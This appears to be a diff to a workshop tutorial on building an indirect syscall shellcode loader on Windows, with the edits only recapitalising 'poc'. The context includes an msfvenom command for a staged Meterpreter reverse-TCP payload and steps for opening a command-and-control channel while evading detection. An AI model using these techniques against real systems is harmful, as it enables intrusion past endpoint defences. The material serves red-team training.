@@ -11,9 +11,9 @@ The **code template** for this tutorial can be found [**here**](https://github.c
 ### Build Indirect Syscall Loader
 | Task Nr.   | Task Description |
 | :---:      | ---              |
-| 1          | Download the indirect syscall loader poc for this chapter.                 |
-| 2          | Most of the code is already implemented in the poc. However, you have to complete the indirect syscall loader by performing the following tasks: <ul><li>Create a new header file ``syscalls.h`` and use the supplied code for ``syscalls.h``, which follows in this playbook. Also include ``syscalls.h`` in the main code as header ``syscalls.h``.</li><li>Import the ``syscalls.asm`` file as a resource and complete the assembly code by adding the missing assembler code for the remaining three native APIs following the scheme of the already implemented code for ``NtAllocateVirtualMemory``. </li><li>Enable Microsoft Macro Assembler (MASM) in the indirect syscall poc in Visual Studio.</li><li>Declare the three missing global variables to hold syscall instruction addresses</li></ul>                 |
-| 3          | Create a staged x64 meterpreter shellcode with msfvenom, copy it to the poc and compile the poc.                |
+| 1          | Download the indirect syscall loader POC for this chapter.                 |
+| 2          | Most of the code is already implemented in the POC. However, you have to complete the indirect syscall loader by performing the following tasks: <ul><li>Create a new header file ``syscalls.h`` and use the supplied code for ``syscalls.h``, which follows in this playbook. Also include ``syscalls.h`` in the main code as header ``syscalls.h``.</li><li>Import the ``syscalls.asm`` file as a resource and complete the assembly code by adding the missing assembler code for the remaining three native APIs following the scheme of the already implemented code for ``NtAllocateVirtualMemory``. </li><li>Enable Microsoft Macro Assembler (MASM) in the indirect syscall POC in Visual Studio.</li><li>Declare the three missing global variables to hold syscall instruction addresses</li></ul>                 |
+| 3          | Create a staged x64 meterpreter shellcode with msfvenom, copy it to the POC and compile the POC.                |
 | 4          | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 5          | Run your compiled .exe and check that a stable command and control channel opens.                 |
 
@@ -24,7 +24,7 @@ The **code template** for this tutorial can be found [**here**](https://github.c
 | 7          | Use **x64dbg** to debug or analyse the loader. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li> <li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li><li>etc.</li></ul>                |
 
 ## Visual Studio
-You can download the poc from the code section of this chapter. The code works as follows, shellcode declaration is done as before.
+You can download the POC from the code section of this chapter. The code works as follows, shellcode declaration is done as before.
 <details>
     
 ```C
@@ -44,7 +44,7 @@ As mentioned at the beginning of this chapter, we want to execute the ``syscall`
 - Get the memory address of the ``syscall`` instruction in the syscall stub by adding the required offset and store it in a variable declared as a global variable.
 
 #### Handle to ntdll.dll
-First, we want to use the following code which uses the function ``GetModuleHandleA`` to open a handle to ``ntdll.dll`` at runtime. This code is already implemented in the indirect syscall poc.
+First, we want to use the following code which uses the function ``GetModuleHandleA`` to open a handle to ``ntdll.dll`` at runtime. This code is already implemented in the indirect syscall POC.
 
 <details>
 <summary>Code</summary>
@@ -65,7 +65,7 @@ First, we want to use the following code which uses the function ``GetModuleHand
 Then we want to use the following code which uses the ``GetProcAddress`` function to get the start address of the respective native function in the memory of ``ntdll.dll`` and store it in a variable declared as a function pointer. 
 
 #### `Task`
-In the indirect syscall poc, this code is implemented only for the native function ``NtAllocateVirtualMemory`` and **must be completed by the workshop attendee** based on the code scheme for ``NtAllocateVirtualMemory`` which can be seen in the code section below.
+In the indirect syscall POC, this code is implemented only for the native function ``NtAllocateVirtualMemory`` and **must be completed by the workshop attendee** based on the code scheme for ``NtAllocateVirtualMemory`` which can be seen in the code section below.
 
 <details>
 <summary>Code</summary>
@@ -102,7 +102,7 @@ In the next step, we want to get the effective memory address from the ``syscall
 </details>  
 
 #### `Task`
-In the indirect syscall poc, this code is implemented only for the native function ``NtAllocateVirtualMemory`` and must be **completed by the workshop attendee** based on the code scheme for ``NtAllocateVirtualMemory`` which can be seen in the code section below.  
+In the indirect syscall POC, this code is implemented only for the native function ``NtAllocateVirtualMemory`` and must be **completed by the workshop attendee** based on the code scheme for ``NtAllocateVirtualMemory`` which can be seen in the code section below.  
 <details>
 <summary>Code</summary>
     
@@ -137,7 +137,7 @@ If it was not possible for you to complete this code section, you can find the c
 To store the memory address from the ``syscall`` instruction of the respective native function, and also to be able to provide the memory address later for the assembly code in the ``syscalls.asm`` file, we declare a global variable for each ``syscall`` address, which is declared as a pointer. 
 
 #### `Task`
-Also in this case in the indirect syscall poc, this code is implemented only for the native function ``NtAllocateVirtualMemory`` and must be **completed by the workshop attendee** based on the code scheme for ``NtAllocateVirtualMemory`` which can be seen in the code section below.
+Also in this case in the indirect syscall POC, this code is implemented only for the native function ``NtAllocateVirtualMemory`` and must be **completed by the workshop attendee** based on the code scheme for ``NtAllocateVirtualMemory`` which can be seen in the code section below.
 
 <details>
 <summary>Code</summary>
@@ -171,7 +171,7 @@ UINT_PTR sysAddrNtWaitForSingleObject;
 Like the direct syscall loader, we no longer ask ``ntdll.dll`` for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called ``syscalls.h``. 
 
 #### `Task`
-The ``syscalls.h`` file does not currently exist in the syscall poc folder, your **task** is to add a new header file named ``syscalls.h`` and implement the required code. The code for the ``syscalls.h`` file can be found in the code section below. You will also need to include the header ``syscalls.h`` in the main code. 
+The ``syscalls.h`` file does not currently exist in the syscall POC folder, your **task** is to add a new header file named ``syscalls.h`` and implement the required code. The code for the ``syscalls.h`` file can be found in the code section below. You will also need to include the header ``syscalls.h`` in the main code. 
      
 Additional information if you want to check the function definition manually should be available in the Microsoft documentation, e.g. for [NtAllocateVirtualMemory](https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/ntifs/nf-ntifs-ntallocatevirtualmemory). 
 
@@ -256,7 +256,7 @@ extern NTSTATUS NtWaitForSingleObject(
 As in the direct syscall loader, we do not want to ask ``ntdll.dll`` for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself. But compared to the direct syscall loader, in the **indirect syscall loader** we only implement a part of the syscall stub directly. That is, we implement ``mov r10, rcx``, ``mov eax, SSN``, but we replace the ``syscall`` instruction with an unconditional jump instruction ``jmp qword ptr``. This allows us to jump to the memory address of the ``syscall`` instruction in the memory of ``ntdll.dll``, and the ``syscall`` and ``return`` instructions are executed in the memory of ``ntdll.dll``. 
      
      
-Also in this case, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** in our indirect syscall poc. To do this, you will find a file called ``syscalls.asm`` in the indirect syscall loader poc directory, which contains some of the required assembler code. Compared to the direct syscall loader poc, in the ``syscalls.asm`` file of the indirect syscall loader poc, we need to be able to call the memory address of the respective syscall. This is necessary to realise the jump in the memory of ``ntdll.dll``. This is done with the following code for the syscall instructions of ``NtAllocateVirtualMemory``.
+Also in this case, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** in our indirect syscall POC. To do this, you will find a file called ``syscalls.asm`` in the indirect syscall loader POC directory, which contains some of the required assembler code. Compared to the direct syscall loader POC, in the ``syscalls.asm`` file of the indirect syscall loader POC, we need to be able to call the memory address of the respective syscall. This is necessary to realise the jump in the memory of ``ntdll.dll``. This is done with the following code for the syscall instructions of ``NtAllocateVirtualMemory``.
      
 The code below shows the assembler code for the syscall stub of ``NtAllocateVirtualMemory`` which is already implemented in the ``syscalls.asm`` file. 
 
@@ -284,7 +284,7 @@ END  ; End of the module
 #### `Task` 
 It is **your task** to add the ``syscalls.asm`` file as a resource (existing item) to the indirect syscall loader project and **complete the assembler code and C code** for the other three missing native APIs ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
 
-If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **direct syscall loader poc**. **Note** that the syscalls IDs are for **Windows 10 Enterprise 22H2** and may not work for your target. You may need to replace the syscalls IDs with the correct syscalls IDs for your target Windows version.
+If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **direct syscall loader POC**. **Note** that the syscalls IDs are for **Windows 10 Enterprise 22H2** and may not work for your target. You may need to replace the syscalls IDs with the correct syscalls IDs for your target Windows version.
 
     
 <details>
@@ -338,7 +338,7 @@ END  ; End of the module
      
     
 ### Microsoft Macro Assembler (MASM)
-We have already implemented all the necessary assembler code in the ``syscalls.asm`` file. But in order for the code to be interpreted correctly within the direct syscall poc, we need to do a few things. These steps are not done in the downloadable poc and must be done manually. 
+We have already implemented all the necessary assembler code in the ``syscalls.asm`` file. But in order for the code to be interpreted correctly within the direct syscall POC, we need to do a few things. These steps are not done in the downloadable POC and must be done manually. 
 
 #### `Task`
 First, we need to **enable support** for **Microsoft Macro Assembler (MASM)** in the Visual Studio project by enabling the option in Build Dependencies/Build Customisations.
@@ -377,7 +377,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="11" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/8db4c57f-6f78-40d8-9775-e94082245c21">
 </p>
 
-The shellcode can then be copied into the direct syscall loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.<p align="center">
+The shellcode can then be copied into the direct syscall loader POC by replacing the placeholder at the unsigned char, and the POC can be compiled as an x64 release.<p align="center">
 <img width="479" alt="12" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/4399d98e-b1d8-44e8-b6e4-cf4fcfb37238">
 </p>
 </details>    
@@ -485,7 +485,7 @@ We can identify the lines of code used to open a handle to ``ntdll.dll`` using `
 </details>
 
 #### `Task`
-Also in the case of the indirect syscall loader we want to check in which module the syscall stub or the assembler instructions of the native functions are implemented and executed. Remember, unlike the direct syscall loader from the previous chapter, in the indirect syscall loader poc we have only implemented part of the syscall stub directly into the loader itself. What results do you expect?
+Also in the case of the indirect syscall loader we want to check in which module the syscall stub or the assembler instructions of the native functions are implemented and executed. Remember, unlike the direct syscall loader from the previous chapter, in the indirect syscall loader POC we have only implemented part of the syscall stub directly into the loader itself. What results do you expect?
      
 <details>
     <summary>Results</summary>
